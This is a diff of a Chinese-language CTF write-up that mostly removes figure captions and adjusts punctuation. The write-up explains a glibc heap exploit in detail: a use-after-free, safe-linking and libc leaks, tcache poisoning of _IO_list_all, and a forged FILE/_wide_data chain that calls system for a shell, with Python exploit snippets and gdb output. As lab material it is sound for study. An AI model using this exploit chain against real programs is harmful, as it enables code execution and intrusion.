@@ -55,11 +55,10 @@ PIE 开着，堆和程序地址都不能照搬本地值；Full RELRO 下 GOT 也
 hello
 ```
 
-删掉槽位 1 后，槽位 0 仍然指着刚释放的 chunk。这个旧指针既能读 tcache 数据，也能在后面改写它
+删掉槽位 1 后，槽位 0 仍然指着刚释放的 chunk，这个旧指针既能读 tcache 数据，也能在后面改写它
 
 ![checksec](images/01-checksec.png)
 
-*图 1*
 
 `notes` 是 32 项、每项 0x30 字节的数组：
 
@@ -79,7 +78,6 @@ Ghidra 看看：
 
 ![dup](images/04-dup-ghidra.png)
 
-*图 2：Ghidra 里复制（`FUN_0010222d`），48 字节结构体直接搬过去，没有任何 malloc*
 
 复制时，程序把结构体字段照搬到目标槽位，其中 `data` 只是一个指针，没有复制它指向的内容，两个槽位共用同一块堆内存
 
@@ -91,11 +89,10 @@ mark_freed(notes[i].data);      /* 防重复删除用的表 */
 memset(&notes[i], 0, sizeof(notes[i]));
 ```
 
-`show` 和 `edit` 不会检查另一个槽位是否还指向这块内存，仍照常读写。
+`show` 和 `edit` 不会检查另一个槽位是否还指向这块内存，仍照常读写
 
 ![show](images/05-show-ghidra.png)
 
-*图 3：Ghidra 里查看（`FUN_00101f85`），`write` 的第三个参数是 size*
 
 `show` 用 `write(1, data, size)` 输出内容，不会在 `\x00` 停下；释放后的 `fd` 也能完整读出来
 
@@ -105,7 +102,7 @@ memset(&notes[i], 0, sizeof(notes[i]));
 fd = next ^ (chunk 地址 >> 12)
 ```
 
-单独释放 chunk0 时，链表为空，读到的就是 `chunk0 >> 12`。再释放相邻的 chunk1，它的 `fd` 是：
+单独释放 chunk0 时，链表为空，读到的就是 `chunk0 >> 12`，再释放相邻的 chunk1，它的 `fd` 是：
 
 ```
 chunk1->fd = chunk0 ^ (chunk1 >> 12)
@@ -132,7 +129,7 @@ dup(1, 3)
 dele(3)
 ```
 
-要拿 libc 地址，我把同一 size 的 chunk 分配 8 个，再留一个 guard。tcache 装满 7 个后，第 8 个释放进 unsorted bin：
+要拿 libc 地址，我把同一 size 的 chunk 分配 8 个，再留一个 guard，tcache 装满 7 个后，第 8 个释放进 unsorted bin：
 
 ```python
 for i in range(7, 15):
@@ -160,18 +157,17 @@ libc_base = u64(show(14, 0x100)[:8]) - 0x21ace0
 
 ![leak](images/02-leak.png)
 
-*图 4*
 
 拿到 libc 基址后，我把 tcache 链改到 `_IO_list_all`，让程序退出时处理伪造的 `FILE`
 
-退出时，`_IO_cleanup` 会遍历 `_IO_list_all`。伪造的 `FILE` 满足下面的检查后会进入 `_IO_OVERFLOW`：
+退出时，`_IO_cleanup` 会遍历 `_IO_list_all`，伪造的 `FILE` 满足下面的检查后会进入 `_IO_OVERFLOW`：
 
 ```c
 if (fp->_mode <= 0 && fp->_IO_write_ptr > fp->_IO_write_base)
     _IO_OVERFLOW(fp, EOF);
 ```
 
-把 vtable 指向 `_IO_wfile_jumps`，并将 `_wide_data->_IO_write_base` 设为 0，退出流程就会继续走到 `_IO_wdoallocbuf`。我在 gdb 里追到最后的间接调用：
+把 vtable 指向 `_IO_wfile_jumps`，并将 `_wide_data->_IO_write_base` 设为 0，退出流程就会继续走到 `_IO_wdoallocbuf`，我在 gdb 里追到最后的间接调用：
 
 ```
 pwndbg> disassemble _IO_wdoallocbuf
@@ -182,7 +178,7 @@ Dump of assembler code for function _IO_wdoallocbuf:
    0x0000000000083b5b <+43>:	call   QWORD PTR [rax+0x68]
 ```
 
-`0xa0` 取出 `_wide_data`，`0xe0` 取出宽字符 vtable，调用目标在偏移 `0x68`。把这个位置填成 `system`；调用时 `rdi` 还是 `FILE *`，所以把 `_flags` 开头布置成 `"  sh;"`，就能让它执行 shell 命令。
+`0xa0` 取出 `_wide_data`，`0xe0` 取出宽字符 vtable，调用目标在偏移 `0x68`，把这个位置填成 `system`；调用时 `rdi` 还是 `FILE *`，所以把 `_flags` 开头布置成 `"  sh;"`，就能让它执行 shell 命令
 
 伪造结构里需要填的 `_IO_FILE` 字段：
 
@@ -196,9 +192,9 @@ Dump of assembler code for function _IO_wdoallocbuf:
 | 0xc0 | `_mode` |
 | 0xd8 | `vtable` |
 
-`_IO_wide_data` 里要用 `0x18`（`_IO_write_base`）、`0x30`（`_IO_buf_base`）、`0xe0`（`_wide_vtable`），假 vtable 的 `0x68` 放 `system`。
+`_IO_wide_data` 里要用 `0x18`（`_IO_write_base`）、`0x30`（`_IO_buf_base`）、`0xe0`（`_wide_vtable`），假 vtable 的 `0x68` 放 `system`
 
-`fake_file`、`fake_wide` 和假 vtable 分别放在三块预先分配的 chunk 里。先占好位置，拿到 libc 基址后再用 `edit` 写入：
+`fake_file`、`fake_wide` 和假 vtable 分别放在三块预先分配的 chunk 里，先占好位置，拿到 libc 基址后再用 `edit` 写入：
 
 ```python
 fake_file = u0 + 0x60      # 0xF0 的 chunk
@@ -210,9 +206,9 @@ add(5, 0xF8, b"W" * 0xF8)
 add(6, 0x80, b"V" * 0x80)
 ```
 
-这三块必须在 unsorted bin 泄漏前分配。否则 `malloc(0xE0)` 可能从刚释放的 `0x110` chunk 切空间，前面算好的地址就变了
+这三块必须在 unsorted bin 泄漏前分配，否则 `malloc(0xE0)` 可能从刚释放的 `0x110` chunk 切空间，前面算好的地址就变了
 
-`tcache[0x30]` 里还剩 chunk1 和 chunk0 两项。把 chunk1 的 `fd` 改成 `_IO_list_all` 后，先分配一次取出 chunk1，下一次分配就会写到 `_IO_list_all`：
+`tcache[0x30]` 里还剩 chunk1 和 chunk0 两项，把 chunk1 的 `fd` 改成 `_IO_list_all` 后，先分配一次取出 chunk1，下一次分配就会写到 `_IO_list_all`：
 
 ```python
 edit(1, p64(io_list_all ^ (u1 >> 12)))
@@ -220,7 +216,7 @@ add(24, 0x20, b"X" * 0x20)                  # 先弹掉 chunk1
 add(25, 0x20, p64(fake_file) + p64(0) * 3)  # 落到 _IO_list_all
 ```
 
-`_IO_list_all` 是 16 字节对齐的，tcache 的 `aligned_OK` 检查能过。第二次 `add` 的 `read` 直接写在 `_IO_list_all` 上，后面 0x18 字节原本就是 0，一起写 0 不影响。
+`_IO_list_all` 是 16 字节对齐的，tcache 的 `aligned_OK` 检查能过，第二次 `add` 的 `read` 直接写在 `_IO_list_all` 上，后面 0x18 字节原本就是 0，一起写 0 不影响
 
 菜单选 12 退出，触发前面这段清理流程
 
@@ -366,4 +362,3 @@ flag{local_test_flag}
 
 ![getshell](images/03-getshell.png)
 
-*图 5*
